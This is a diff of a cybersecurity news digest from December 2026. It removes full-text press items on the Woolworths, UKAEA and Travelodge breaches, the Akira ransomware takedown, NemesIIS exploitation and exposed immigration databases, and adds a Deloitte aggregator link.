-Get a demo of Token Security today.
-
-Sponsored and written by Token Security.
 
 ### [Blockchain-Powered Malware: How 16 Open VSX Extensions Turned Ethereum into C2](https://unit42.paloaltonetworks.com/open-vsx-solidity-malware-ethereum/)
 2026-12-15 · Palo Alto Unit 42 · Palo Alto Networks
@@ -5340,60 +5280,6 @@ Thanks for having me. I’ve always admired the show and I’m glad to be on.
 Sasha Ingber:
 
 Thanks for listening to this episode of SpyCast. If you liked the episode, give us a follow on Apple, Spotify, or wherever you get your podcasts and leave us a rating or a review. It really helps. If you have any feedback or you want to hear about a particular topic, you can reach us by email at spycast@spymuseum.org. I’m your host, Sasha Ingber, and this show is brought to you by N2K Networks, Podville Media, and the International Spy Museum in Washington DC.
-
-### [Woolworths reports $180 million sales loss after cyberattacks](https://www.bleepingcomputer.com/news/security/woolworths-reports-180-million-sales-loss-after-cyberattacks/)
-2026-12-15 · Bleeping Computer
-Evidence: press · single source · full text
-
-> Although Woolworths has not shared further details, a cybercriminal using the KrimCo handle has claimed responsibility for the cyberattack on the Exploit Russian cybercrime forum
-
-Australian retail giant Woolworths reported $180 million in sales losses after a cyberattack forced it to shut down online shopping last week.
-
-The company said it had to temporarily take some services offline to isolate affected systems. Woolworths disclosed another breach two weeks ago, saying attackers accessed a database containing the data of up to 14 million Australian customers, but that financial information and credentials were not affected.
-
-Woolworths also noted that the two cyberattacks have not impacted Woolworths supermarkets and that all stores remained open to customers.
-
-The retail giant has not disclosed when it discovered the breach or whether it received a ransom demand, and a Woolworths spokesperson has yet to respond to a request for comment after BleepingComputer reached out last week for more details on the two incidents.
-
-Woolworths provided more information in an Australian Securities Exchange (ASX) notification on Monday, stating that the attack disrupted distribution center and store operations with sales losses reaching $180 million.
-
-"Since the second incident commenced on 8 December, Group sales to 13 December have been negatively impacted by approximately $180 million with an impact of approximately $140 million in Australian Food," the retail giant said.
-
-"Until eCommerce operations and system functionality are restored, a further impact to sales and earnings is expected. The full financial impact will depend on the duration and extent of the ongoing disruption from the cyber incident."
-
-While it couldn't share a timeline for its restoration efforts, Woolworths said its teams are working to bring all affected systems and services back online as soon as possible.
-
-The company is also working with the Australian Signals Directorate, the National Office of Cyber Security, government agencies, and external cybersecurity experts to investigate the breach's full scope and impact.
-
-Although Woolworths has not shared further details, a cybercriminal using the KrimCo handle has claimed responsibility for the cyberattack on the Exploit Russian cybercrime forum.
-
-​KrimCo asks for between $100,000 and $200,000 for a 90GB archive of data allegedly stolen from Woolworths' systems, containing the names, email addresses, phone numbers, dates of birth, and addresses of more than 10 million individuals.
-
-Founded in 1924, Woolworths is now Australia's largest supermarket chain, with over 190,000 employees and nearly 1,900 stores visited by 24 million customers every week.
-
-Woolworths has disclosed no other major incidents before, but its MyDeal subsidiary was hit by a data breach affecting 2.2 million customers in October 2022.
-
-While it is not yet known whether the two incidents are connected, the Woolworths breaches come on the heels of another major cybersecurity incident disclosed by Coles, Australia's second-largest retailer.
-
-3,000 AI builds later, ask us anything
-
-On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
-
-Bring your questions and get candid insights!
-
-Register and ask your question
-
-Related Articles:
-
-Woolworths shuts down website, online shopping after new breach
-
-Woolworths discloses data breach affecting up to 14 million Australians
-
-Australian retail giant Coles investigates cybersecurity incident
-
-Deloitte discloses data breach affecting employee payroll info
-
-Australia Post discloses data breach affecting 5 million customers
 
 ### [The 5 attack paths your AI red team keeps missing](https://www.csoonline.com/article/4260489/the-5-attack-paths-your-ai-red-team-keeps-missing.html)
 2026-12-15 · CSO Online
@@ -7669,14 +7555,6 @@ Defending the inbox against prompt injection attacks | Microsoft Defender for Of
 
 The post Agentic offensive framework used in software supply chain attack affecting hundreds appeared first on Microsoft Security Blog.
 
-### [Cops seize $3M in ransoms, disrupt 300+ servers and domains in Akira crackdown dubbed 'Operation Dystopia'](https://www.theregister.com/cyber-crime/2026/12/14/cops-seize-3m-in-ransoms-disrupt-300-servers-and-domains-in-akira-crackdown-dubbed-operation-dystopia/5316494)
-2026-12-14 · The Register Security
-Evidence: press · 4 sources · full text
-
-> The ransomware group, believed to be based in Russia, has carried out at least 1,830 confirmed attacks in the US, targeting school districts, hospitals, financial institutions,...
-
-International police seized millions of dollars in cryptocurrency and disrupted more than 300 servers and domains used by notorious ransomware gang Akira. The Russia-linked crew has targeted tens of thousands of businesses and critical infrastructure providers across Europe, North America, and Asia. The years-long effort, dubbed Operation Dystopia, culminated in a series of actions on December 9, including the arrest of one suspect in Romania who is believed to be a bulletproof hosting provider for Akira and other cybercrime groups. Law enforcement and judicial authorities also imaged more than 750 servers and sent more than 600 notifications to internet service providers about additional servers suspected of being used by Akira in violation of the providers’ terms of service. US authorities seized about $3 million in ransom payments, and beginning in November 2025, started to notify more than 1,650 victims worldwide, including more than 1,000 in America, that they were being targeted by Akira, allowing dozens of US victims to avoid the costs of encryption. The ransomware group, believed to be based in Russia, has carried out at least 1,830 confirmed attacks in the US, targeting school districts, hospitals, financial institutions, and critical infrastructure. As of December, the FBI estimates that American victims had paid roughly $400 million in ransom demands. “The Akira ransomware group profited from a widespread cyber extortion campaign that impacted victims around the world,” FBI Cyber Branch chief Brett Leatherman said in a statement on Monday. “Alongside our partners, the FBI disrupted key infrastructure used by Akira, seized over $3 million in cryptocurrency, and warned more than 1,000 potential victims, allowing dozens to avoid encryption.” Law enforcement and judicial authorities from Finland, France, Germany, Italy, Japan, the Netherlands, Poland, Romania, Sweden, Switzerland, the UK, and the US participated in Operation Dystopia, along with support from private-sector security shops Bitdefender, Intel 471, Group-IB, and Qintel. Akira has been active since March 2023. It’s one of the many splinter groups that emerged after Conti disbanded in 2022, and has remained one of the most prolific ransomware gangs ever since. The group has amassed nearly $241 million in ransomware proceeds since September 2025 and has targeted more than 12,000 victim organizations worldwide since its inception, according to Europol. ®
-
 ### [Same Hooks, Faster Builds: AI Sharpens Year-End and Holiday Phishing](https://blog.knowbe4.com/ai-year-end-holiday-phishing-lures)
 2026-12-14 · KnowBe4 Blog
 Evidence: first-party · single source · full text
@@ -8503,14 +8381,6 @@ Malwarebytes Scam Guard helps you analyze suspicious links, texts, and screensho
 
 Available with Malwarebytes Premium Security for all your devices, and in the Malwarebytes app for iOS and Android.
 
-### [Microsoft's NemesIIS nightmare deepens as ransomware crews pile in](https://www.theregister.com/cyber-crime/2026/12/14/microsofts-nemesiis-nightmare-deepens-as-ransomware-crews-pile-in/5316408)
-2026-12-14 · The Register Security
-Evidence: press · 36 sources · full text
-
-> Microsoft's NemesIIS vulnerability is now being exploited to deploy ransomware, while separate research suggests dozens of US government organizations have already fallen victim...
-
-Microsoft's NemesIIS vulnerability is now being exploited to deploy ransomware, while separate research suggests dozens of US government organizations have already fallen victim to attacks exploiting the critical flaw. Palo Alto Networks' Unit 42 researchers revealed over the weekend that an attacker had exploited the vulnerability to deploy Sorry ransomware, a strain that emerged earlier this year, on an unpatched Microsoft Exchange server the security firm was running as a honeypot. The attack requires little in the way of hands-on work from the crooks, with file encryption potentially beginning within seconds of successful exploitation. The ransomware runs in memory using legitimate Microsoft processes, making it harder for security tools that rely on file-based detection to spot. Unit 42, which sighted a second deployment of Sorry ransomware over the weekend, warned that the attack could disrupt a number of Exchange services, including Outlook on the web. The researchers have also seen crooks exploiting NemesIIS for purposes other than extortion, including attempts to install cryptocurrency miners and gain a more permanent foothold on vulnerable servers. Meanwhile, researchers at threat intelligence firm SOCRadar have uncovered evidence suggesting US government systems were compromised within hours of proof-of-concept exploit code becoming publicly available last Wednesday. One attacker left their own server exposed to the internet, giving researchers access to logs detailing their apparent hacking successes. SOCRadar's initial analysis identified apparent compromises of 83 hosts across 65 organizations, including 44 US local government organizations, 10 state bodies, and 10 federal entities. Among the apparent victims are federal court units and systems belonging to the departments of Energy and the Interior. The remaining organization is an unnamed foreign ministry. The attacker appears to have obtained SYSTEM-level privileges – the highest level of access on a Windows machine – on 25 of those hosts. In an update, SOCRadar raised the count to 92 hosts with webshells across 78 organizations, with SYSTEM-level execution recorded on 38 hosts. Including systems where code executed but no webshell could be written, the attacker's records indicated compromises across 96 organizations. Military systems and defense contractors also appear on the attacker's target lists, although SOCRadar found no evidence in the logs that these attempts were successful. The researchers warned that the figures come from the attacker's own records and have not been independently verified. There are also indications that the attacker may have had some AI assistance. SOCRadar said the way the operator organized their tasks was consistent with the use of an AI agent, although neither the operator's identity nor the involvement of AI has been conclusively established. Microsoft patched NemesIIS, tracked as CVE-2026-142748 and assigned a CVSS severity score of 9.8, as part of last week's Patch Tuesday release. The flaw allows an unauthenticated attacker to remotely execute code on vulnerable servers running classic ASP.NET. The bug was jointly reported to Redmond by Searchlight Cyber and OpenAI on December 2. By Wednesday evening, Huntress researchers told The Register they'd already counted 1,579 compromised IIS servers across 1,437 organizations. US federal civilian executive branch agencies were required to address the vulnerability, having been given until Saturday by CISA, which added NemesIIS to its Known Exploited Vulnerabilities catalog last week. Over in the UK, the NCSC advised organizations to take affected servers off the network where possible and replace them with patched ones. Unfortunately for admins, installing Microsoft's patches may not be enough. Both Unit 42 and SOCRadar have observed attackers targeting ASP.NET machine keys, which, if stolen, could let crooks regain access to a server even after the original vulnerability has been patched. Unit 42 recommends rotating ASP.NET machine keys as well as applying the patches, and investigating affected systems for signs of compromise. Admins who spent the weekend patching Microsoft's latest mess aren't necessarily out of the woods yet. ®
-
 ### [UK Blames Russia's FSB For June Cyber-Attack on Energy Sector](https://www.infosecurity-magazine.com/news/uk-fsb-centre-16-energy-cyber/)
 2026-12-14 · Infosecurity Magazine
 Evidence: press · 2 sources · full text
@@ -9237,14 +9107,6 @@ It's unclear how the attacker obtained the ability to push commits and tags as t
 
 Users who have downloaded the affected MCP server are advised to revert to a safe version, block known network indicators, and rotate every possible secret the machine could reach from a clean device.
 
-### [UK nuclear fusion agency pulls plug on Microsoft services after cyberattack](https://www.theregister.com/cyber-crime/2026/12/14/uk-nuclear-fusion-agency-pulls-plug-on-microsoft-services-after-cyberattack/5316366)
-2026-12-14 · The Register Security
-Evidence: press · 2 sources · full text
-
-> News of the breach came just a day after the UK's National Cyber Security Centre (NCSC) urged organizations to take immediate action to address a critical vulnerability in...
-
-Britain's national nuclear fusion research agency is still picking up the pieces following a cyberattack last week that forced it to suspend access to some Microsoft services. The UK Atomic Energy Authority (UKAEA) first disclosed the incident on Thursday, saying it had shut down the services "as a precautionary measure." While UKAEA hasn't specified which services were affected, The Sunday Times reported that staff were still unable to access their email and Microsoft Teams on Saturday. Employees were warned the disruption will likely continue this week and could affect their ability to carry out "productive or operationally critical work." UKAEA has yet to disclose how the attackers got in or whether they made off with any data, which could potentially include sensitive scientific research and intellectual property. News of the breach came just a day after the UK's National Cyber Security Centre (NCSC) urged organizations to take immediate action to address a critical vulnerability in Microsoft's .NET Framework, dubbed NemesIIS. The bug, tracked as CVE-2026-142748 and assigned a CVSS severity score of 9.8, allows unauthenticated attackers to remotely execute code on vulnerable systems and is already being exploited in the wild. Whether the flaw had anything to do with the UKAEA intrusion remains unknown. The agency hasn't identified a culprit, but told The Guardian there was "no evidence to suggest the involvement of a hostile state or criminal network." The breach comes amid a global race to make nuclear fusion a commercially viable source of low-carbon energy. The British government alone committed more than £2.5 billion to fusion energy over five years, including £1.3 billion to advance plans for a prototype power plant at a former coal-fired power station in Nottinghamshire. UKAEA, which operates research facilities in South Yorkshire and Cumbria, insists the incident hasn't compromised the safety or security of any of its operational sites. In an update published on Saturday, the agency confirmed that it had contained the intrusion and was working with the NCSC and external cybersecurity experts to assess its impact. "Recovery work is underway as part of a carefully managed, phased return to normal operations," UKAEA said. Employees have been told to stay in regular contact with their line managers about working arrangements, and the agency hasn't set a date for restoring all affected IT services. UKAEA did not respond to The Register's questions. The intrusion is the latest in a spate of cyberattacks on British government bodies. Late last month, the Department for Work and Pensions (DWP) was forced to take several of its online services offline following an intrusion that Prime Minister Andy Burnham said was likely facilitated by AI tools. Burnham also revealed the NCSC had received more reports of AI-assisted cyberattacks in November alone than in the previous six months combined. There's no indication yet that AI played a role in the UKAEA breach. In a particularly timely announcement on Monday, the Civil Nuclear Constabulary (CNC), the specialist police force tasked with protecting Britain's civil nuclear infrastructure, put out a call for cybersecurity specialists to help it fend off increasingly sophisticated threats from criminals and hostile states. Anyone who fancies the unenviable task of heading up the force's cybersecurity function can expect a starting salary of £72,197 ($92,947).®
-
 ### [New China-linked spyware can outlast reboots, resets, and firmware updates](https://www.csoonline.com/article/4260369/new-china-linked-spyware-can-outlast-reboots-resets-and-firmware-updates.html)
 2026-12-14 · CSO Online · ESET
 Evidence: press · single source · full text
@@ -9488,14 +9350,6 @@ The government is also making it easier for officers to obtain evidence during i
 The UK remains a popular target for cybercriminals and state-sponsored actors and could come under fire next year as it hosts the presidency of the G20.
 
 In November, the government’s Department of Work and Pensions (DWP) was forced to take key welfare services offline after it came under attack.
-
-### [Travelodge checks in with customers after booking system breach](https://www.theregister.com/cyber-crime/2026/12/14/travelodge-checks-in-with-customers-after-booking-system-breach/5316320)
-2026-12-14 · The Register Security
-Evidence: press · single source · full text
-
-> Travelodge has had an unwelcome guest in its booking system, potentially exposing customers' personal information and details of their hotel stays
-
-Travelodge has had an unwelcome guest in its booking system, potentially exposing customers' personal information and details of their hotel stays. In an email sent to affected customers, seen by The Register, the budget hotel chain confirmed that an unauthorized party gained access to its booking system and may have taken guests' names, phone numbers, postal addresses, email addresses, and booking information, including hotel locations and stay dates. “We recently identified a cyber security incident in which some customer information may have been accessed by an unauthorised party,” a Travelodge spokesperson told The Register. “Based on our investigation to date, there is no indication that any payment card details or financial information were accessed.” Travelodge declined to say how many customers were affected, when the intrusion took place, or how its systems were compromised. The news comes just one week after Premier Inn reported spotting unauthorized access to some guest booking information – again leaking names, phone numbers, email addresses, hotel locations, and stay dates. A Reg reader and Premier Inn customer sent an email to us showing that the hotel chain was issuing new Booking Reference Numbers for all upcoming bookings taking place after today (December 14th). The email said "The new booking reference number will be sent in a new confirmation email which will arrive in the coming days." So not going to look at all like a phishing attempt then. It added: "As a reminder, we do not proactively use WhatsApp to contact our guests and will never ask for payment via link over WhatsApp or email. Please remain vigilant. If you receive a WhatsApp or email asking you for information about your booking, please: Do not click on any payment link, Do not make any payments, Do not respond to any messages, Contact your bank or payment card provider immediately if you've already made a payment in response to a suspicious message." The hotel chain says it has brought in independent cybersecurity specialists to investigate the incident and notified the UK's Information Commissioner's Office (ICO). In the meantime, customers looking to amend or cancel their bookings will have to do so by email. Travelodge has temporarily disabled both functions on its website as a precaution while it investigates the intrusion. The company says existing reservations remain valid and customers who have already requested a cancellation or amendment to a flexible-rate booking won't be penalized if Travelodge takes a while to get back to them. Of particular concern is the prospect of crooks getting their hands on details of customers' upcoming stays. Beyond giving scammers much of the information they'd need to put together a convincing phishing email, the data could also tell them when someone is likely to be away from home. Travelodge hasn't specified whether future bookings are among those affected, but is warning customers to be particularly wary of unsolicited messages referring to their reservations. "For example, someone may attempt to impersonate Travelodge, refer to your booking details to make their communications appear genuine, or persuade you to disclose additional personal or payment information," the email, signed by Travelodge's head of customer services Paul Gernon, reads. Travelodge specifically notes that it doesn't proactively contact guests via WhatsApp and says it will never ask customers to verify their bookings, update their personal details, or make a payment via email, phone, or messaging services. Travelodge also tells customers there's no need to contact the company if they receive a suspicious message. Those wanting to cancel their stay, on the other hand, will have to join the customer service queue. The hotel chain says it typically takes one to three business days to respond. ®
 
 ### [The cloud’s External layer: how pentesters cross the first trust boundary](https://securelist.com/how-pentesters-cross-the-first-trust-boundary/122280/)
 2026-12-14 · Securelist (Kaspersky) · Kaspersky
@@ -10107,17 +9961,13 @@ Xavier Mertens (@xme) Senior ISC Handler | SANS Principal Instructor | Freelance
 2026-12-14 · Google News: Deloitte · Deloitte
 Evidence: aggregator · single source · no text
 
+### [Deloitte payroll data breach exposes US employee information](https://news.google.com/rss/articles/CBMiugFBVV95cUxORUNPQjl3UzBDQTlQUDlxWWx6RlRfU0NOQjZMUzJvRlJXOGZEdUVkMDQ3bk03aWJjY1VhUFRWMzg4aXN5LTJobTFDRUNxSkR6aFkwVVZzOTdwRnlwWjBJeGQ2d05KOWtpWkdxeDJzMDdlVF9mRUdJS1E4TjNPTE1sb1FLZ2swZGQ2M0tUenZqa2FhRXZsdXF4Q2JwcEZWZHdjdlU5THVIVlItWTJlTnhvMEtOMEw1UWhCMnfSAb8BQVVfeXFMT1lDcDhaaERRa1h2VXFEM29nX25tajc3VV9jZnQtT0dpeEw2dFphcHRkLTNFSjcwZHBGVE9hWWV5UWpHOGl5TVdnNHVIdGdHZUstSTVwUFRZWmY3S1NGdWo2SllRNkw1N0oxM2FlZnkxdGtLcFVERlpSRWRrYWJLcDBSSW5xYUN4aUVFbnkwRGJCVVlBQVR5eUYzbG9vYXZPdEp6Z3oyRllCY0FyMWhUdzRzdndGSnBTaHBQM29DZVE?oc=5)
+2026-12-14 · Google News: Deloitte · Deloitte
+Evidence: aggregator · single source · no text
+
 ### [What is ARTEX? A cybersecurity expert explains hackers’ new AI-powered tool](https://news.google.com/rss/articles/CBMirAFBVV95cUxOcXpTWFZYdV9WWC1uZWp0LWlaVkpYcUNDazZ5Z0E1cno5M1lOeS11MnJ1YU9INlJVdFZHVFZZbnZSdVJWOU5laFVkWkJWdHROY2Zua3RQaUhxaHppYXROYnhsLXZON3VrSG5tWHJXMmppQS1sNWZHQWpCczNCS0JDSHFzeVNpRUVyMjlNdHVteUo3SW4tRnItZEJWZ2htaEktOVRuNldpYzBJTDRF?oc=5)
 2026-12-14 · Google News: Trellix · Trellix
 Evidence: aggregator · aggregator only · no text
-
-### [Australian supermarket Woolworths using ‘manual procedures’ to get food into stores after cyberattacks](https://www.theregister.com/security/2026/12/14/australian-supermarket-woolworths-using-manual-procedures-to-get-food-into-stores-after-cyberattacks/5316291)
-2026-12-14 · The Register Security
-Evidence: press · single source · full text
-
-> Australian retail giant Woolworths says cyberattacks have left it reliant on “a combination of system-driven and manual procedures to ensure stock continues to flow into stores
-
-Australian retail giant Woolworths says cyberattacks have left it reliant on “a combination of system-driven and manual procedures to ensure stock continues to flow into stores.” In a Monday stock market filing [PDF], the company makes it clear that it’s suffered two cyberattacks, one on December 4 and another on December 8. The first saw the retailer take down its loyalty program, the second saw it temporarily shutter e-commerce operations. The December 8 incident also caused what Woolworths described as “disruption to distribution centre and store operations” and a subsequent “impact on availability across stores “in Australia and New Zealand.” That’s compliance speak for “we can’t get all products into supermarkets right now.” Which is no small matter given Woolworths has at least 35 percent of the Australian grocery market. “All distribution centres remain open, stock is flowing into stores and we are leveraging our network to adjust source of supply and progressively address availability by product category and state,” the statement reveals. The chain hasn’t offered any details about the incidents and says it is “not yet able to provide a timeline on when all services and systems will be restored but is working as quickly as possible to restore systems and e-commerce operations in a staged, safe and secure way.” Until then, manual processes – reportedly Google Sheets – are helping to keep food flowing in the run-up to Christmas. Search for MH370 resumes The search for missing Malaysian Airlines flight MH370 has resumed. The Boeing 777 disappeared in March 2014, sparking extensive searches of the Indian Ocean that failed to find the plane and its 239 passengers and crew. The government of Malaysia authorized further searches and the nation’s Ministry of Transport last week announced the resumption of the effort to find the plane. Marine robotics outfit Ocean Infinity is again conducting the search, in an area south and west of Australia. A search that ended in January 2026 covered around half of the planned search area without finding the plane. It’s thought that the plane suffered a failure of some sort that left its crew incapacitated and saw the 777 fly until its fuel ran out and then crash into the ocean. Analysis of pings to satellites informed decisions about the search zones in the Indian Ocean. Parts of the plane washed up in Africa and analysis of drift patterns from the suspected crash site reinforced theories of the location where the plane’s journey ended. But searches of the sea floor have never found the plane. Malaysia’s government has vowed to find the 777 and solve the riddle of the flight’s fate. Korean giants back local AI chipmaker Rebellions South Korea’s SK Telecom last week announced it had racked and stacked 40 servers running the Rebell 100 NPU developed by local company rebellions.ai which offers rack-scale systems for inferencing workloads. Deputy Minister for Information and Communication Policy Lee Do-kyu hailed the implementation as an important step toward demonstrating the real-world performance of South Korean AI chips and therefore their suitability for more buyers. South Korean press report that Samsung is now considering a $300 million investment in rebellions.ai. Chinese chipmaker unveils RISC-V datacenter monster China’s Hengyi Era last week announced a RISC-V chip named the Changfeng-1 that it claims boasts SPECint2006 performance to rival recent processors from AMD and Intel. The 128-core chip can run at 3GHz and Hengyi Era suggests it won’t create a bottleneck for applications that see GPUs and CPUs interact, meaning it is ideal to run in AI datacenters. The company has also created a code migration tool to shift apps written for x86 to RISC-V. China is increasingly keen on the permissively licensed RISC-V architecture because it allows local firms to build advanced processors without relying on proprietary tech developed outside the country. Australia fines a social media company peanuts Australia’s eSafety Commissioner has levied its first fine for non-compliance with the nation’s requirement that social media companies not allow people under 16 to hold accounts. The regulator slapped TikTok with a AUD$346,000 fine ($226,000, £175,000) for allegedly failing to respond to requests for info that demonstrate its compliance. Social networks say they’ve removed millions of accounts and eSafety cited data saying 30 percent of Australian teens have reported losing access to at least one social media account. Teens, however, say they’ve often regained access to social media – often due to flimsy age verification tools. Prime Minister Anthony Albanese has framed the ban as akin to laws preventing under-18s from buying or drinking alcohol – somewhat symbolic, but also setting a cultural behavioural baseline that helps parents to steer their children’s behaviour. HPE making more servers in India HPE last week announced it has doubled its server manufacturing efforts in India by “adding two server product lines to its locally manufactured portfolio.” The tech giant outsources the work to an Indian manufacturing partner. More than half of HPE servers deployed in India are already manufactured locally. ® Asia In Brief will return on January 11, 2027.
 
 ### [Risky Bulletin: Dutch ISP replaces 11,000 modems after hack](https://risky.biz/RBNEWS646/)
 2026-12-14 · Risky Business News
@@ -10738,14 +10588,10 @@ The rest of the report's hardening advice consists of Defender product settings 
 Evidence: aggregator · single source · no text
 
 ### [Deloitte Discloses Cyberattack on US Employee Payroll Records](https://news.google.com/rss/articles/CBMiekFVX3lxTE13cThvMFJubUl2dlN4MDg4bnV2NkZTczFYNElQajNpZVpwbGNQUFpIZFN3YmZTVHl6RU9MZEs2NWFUNEpkM2hlblNibFR5V2xFR3F5UHJXWFFTM05zcnliQkxoNHBXdzFQRy1BR2thQWo0aE1FQTVqS3F3?oc=5)
-2026-12-12 · Google News: PwC · Deloitte
-Evidence: aggregator · aggregator only · no text
-
-### [Deloitte US payroll records accessed in September cyber breach; personal data of some employees affected](https://news.google.com/rss/articles/CBMikwJBVV95cUxQaXB0d0V6YlV4LWJvLW5UeW4wazA4dzdhVUhLQm1SQk1rSkROc2VSS2stVjVXQ1FEZnItYXlCYWtvWll4enljeTFvQmctV05ndHh2ZW4yaEcxeHJWaTVzR2tBUUtaNF83VnJ2cklGMF9ZS2FQRVRwSFhBbnNQVjVncS1GWHI0SHM0UGF4VXozRGJ3M3gtWGpTTXQ4M2dlV1pQSFJ3ZWFEQmFFU0xZMTJ5Zzk2NzZONFU3MFNDMkRxbWJiLXlJaHB0TEFINEEyZndBSk9tUWRWdVdBQ010T0hNT3BZdTFuRjJGV0JSeG1NTVE3WllZNTREdDBWQmZDanhMTnNIVGpET1JudTJOXzY4d2dma9IBmAJBVV95cUxNd3F5SWpBbjBLZG1zZVhzZnFJUE5BRVhvOW5FbDBYRUQxN0UyWlRLa0dMQjlwdVNjRGpUeFB4dG0tOEFwQ0JFY3A1X2VXTlNRck1FTkJ2X05nbHo5bnBlZFhWazZvM0lDamVOVlJEb2xOMUE4NElKd3BCRWRjQmN2UFpkVGRTSmsxaDNWbWtnVGw4OVdLZkZTWHFIdTJYNkk4NFM2Z1hibzlOMTJvUkc1WGxHRWFaQUxhQmtUWHZmUG5Nc3BUS3hRU1pKZWd0NlkxWVp4RmVoTUZqZTM1OENiQXQ4SEg5VWZwM25kTXlFalNjaDhsNk9hbXJ6akZnbnJtUFE2ZlppTTE0XzlVV19KYl9qWEpLcnds?oc=5)
 2026-12-12 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
 
-### [Deloitte U.S. payroll data breach: employee records affected](https://news.google.com/rss/articles/CBMiiAFBVV95cUxNdXFlTWd1TEx6Mld4RHZyT0g0b3lMNG00c3RFX3pab05vWG53RWNtR1Q5dWVYcXdwTUFzVFJVX0RDaW9fZkJqVUpJUldVTklESXdvS3d6Z3RTMVM5NHd3SUlHTndYVmdUdkV4cHNGVDlBOE1uNkZYektMNXdLMGhWQ1pJaHpaemIy?oc=5)
+### [Deloitte US payroll records accessed in September cyber breach; personal data of some employees affected](https://news.google.com/rss/articles/CBMikwJBVV95cUxQaXB0d0V6YlV4LWJvLW5UeW4wazA4dzdhVUhLQm1SQk1rSkROc2VSS2stVjVXQ1FEZnItYXlCYWtvWll4enljeTFvQmctV05ndHh2ZW4yaEcxeHJWaTVzR2tBUUtaNF83VnJ2cklGMF9ZS2FQRVRwSFhBbnNQVjVncS1GWHI0SHM0UGF4VXozRGJ3M3gtWGpTTXQ4M2dlV1pQSFJ3ZWFEQmFFU0xZMTJ5Zzk2NzZONFU3MFNDMkRxbWJiLXlJaHB0TEFINEEyZndBSk9tUWRWdVdBQ010T0hNT3BZdTFuRjJGV0JSeG1NTVE3WllZNTREdDBWQmZDanhMTnNIVGpET1JudTJOXzY4d2dma9IBmAJBVV95cUxNd3F5SWpBbjBLZG1zZVhzZnFJUE5BRVhvOW5FbDBYRUQxN0UyWlRLa0dMQjlwdVNjRGpUeFB4dG0tOEFwQ0JFY3A1X2VXTlNRck1FTkJ2X05nbHo5bnBlZFhWazZvM0lDamVOVlJEb2xOMUE4NElKd3BCRWRjQmN2UFpkVGRTSmsxaDNWbWtnVGw4OVdLZkZTWHFIdTJYNkk4NFM2Z1hibzlOMTJvUkc1WGxHRWFaQUxhQmtUWHZmUG5Nc3BUS3hRU1pKZWd0NlkxWVp4RmVoTUZqZTM1OENiQXQ4SEg5VWZwM25kTXlFalNjaDhsNk9hbXJ6akZnbnJtUFE2ZlppTTE0XzlVV19KYl9qWEpLcnds?oc=5)
 2026-12-12 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
 
@@ -11920,14 +11766,6 @@ Scammers always exploit the hype surrounding popular releases, and users should 
 KnowBe4 empowers your workforce to make smarter security decisions every day. Over 70,000 organizations worldwide trust the KnowBe4 Platform to strengthen their security culture and reduce workforce risk.
 
 Netcraft has the story: https://www.netcraft.com/blog/fake-gta-vi-download-use-clickfix-to-deliver-hijackloader
-
-### [VIP passports exposed by Swiss cheese border security](https://www.theregister.com/security/2026/12/11/vip-passports-exposed-by-swiss-cheese-border-security/5316083)
-2026-12-11 · The Register Security
-Evidence: press · single source · full text
-
-> Exploiting vulnerabilities allowed him to access various systems related to international and domestic passport databases, e-visa applications, immigration dashboards, and the...
-
-Security flaws in six countries' immigration systems exposed passport scans and travel records belonging to world leaders, tech bosses, royals, and other travelers, according to researcher Eaton Zveare. Zveare said the passport scans of former UK prime ministers Sir Tony Blair and Boris Johnson – as well as UK royals Harry Mountbatten-Windsor, Meghan Markle, and Edward Mountbatten-Windsor – were among the cache exposed by the security flaws. Asked about the exposed British passport records, a UK government spokesperson told The Register: "We are urgently investigating a potential breach of British nationals' data from international databases. While that investigation continues, it would be inappropriate to comment further." Also affected were tech magnates Sam Altman and Bill Gates, European politicians Emmanuel Macron, Frank-Walter Steinmeier, and António Costa, and Indian prime minister Narendra Modi, all of whom had their visa applications exposed, revealing passport and contact details. Presenting his findings at the Black Hat Europe conference, held in London this week, Zveare said that he gained access to passport, visa, and immigration databases, in some cases with administrative privileges. "The issues in Nigerian immigration systems were so plentiful that the entire Black Hat Europe talk could have been dedicated to this country alone," Zveare writes. Exploiting vulnerabilities allowed him to access various systems related to international and domestic passport databases, e-visa applications, immigration dashboards, and the Border Management Information System (BMIS), software used at border control. This level of access gave Zveare the privileges to approve or deny passport applications, issue refunds, or alter fees, he said. In the case of the immigration-related dashboards, Zveare said accessing them required no login whatsoever, although it wasn't this easy across the board. Accessing Nigeria Immigration Service's passport back-office system required modifying front-end JavaScript code to bypass token refresh errors before inserting hardcoded admin roles and embassy codes to gain admin rights. Accessing the BMIS was a case of exploiting sensitive APIs that responded to requests without authorization. With admin privileges to the BMIS, which Zveare described as seemingly vibe-coded, the researcher said he could have flagged individuals for border investigations, or added them to a watch list or stop list. Zveare said the system used multi-factor authentication, IP and country restrictions, and geofencing to protect against misuse, but it wasn't enough to stop him from accessing it. The researcher gained admin access to various other systems related to immigration control, e-visa platforms, deportation portals, and passport databases using similar API and token flaws. Other affected countries included Ethiopia, Fiji, Sri Lanka, Zambia, and Ghana. Zveare said all the vulnerabilities had been fixed before he presented his findings at Black Hat Europe. After he began outreach efforts in late 2025/early 2026, disclosure and remediation stretched over months, although response times varied sharply between countries. The computer emergency response teams (CERTs) of Nigeria and Fiji responded, although the rest never got back to Zveare, who was forced to report the issues through other channels, such as the vendors who developed the systems. Ethio-CERT was one of the teams that never responded, but by contrast, the vendor of its e-visa portal, Ethiopian Airlines, responded in one minute via LinkedIn. It took four months to remediate the vulnerabilities in this case, though, Zveare said. The researcher also criticized Fiji's CERT for not rolling out fixes until October 12, eight months after he made initial contact in February, although the team is new and underfunded, he said. Sri Lanka's contractor fixed the reported flaws within two days, while Zambia's vulnerable service was taken offline within three. Ghana's system was taken down more than two weeks after the initial report, following repeated attempts to reach the contractor. The affected systems held millions of passport, visa, and passenger records, Zveare said, although the number of unique individuals exposed is unclear. Some people, including Prince Harry and Bill Gates, appeared in multiple systems. ®
 
 ### [2027 Cybersecurity Predictions: AI, Attackers, and Exposure](https://www.rapid7.com/blog/post/it-2027-cybersecurity-predictions-ai-attackers-exposure)
 2026-12-11 · Rapid7 Blog · Rapid7
@@ -13931,49 +13769,63 @@ ae69dab74fa773597a49fa1258add8d2: Lattice Node.js wrapper
 
 According to CNET. Read their review →
 
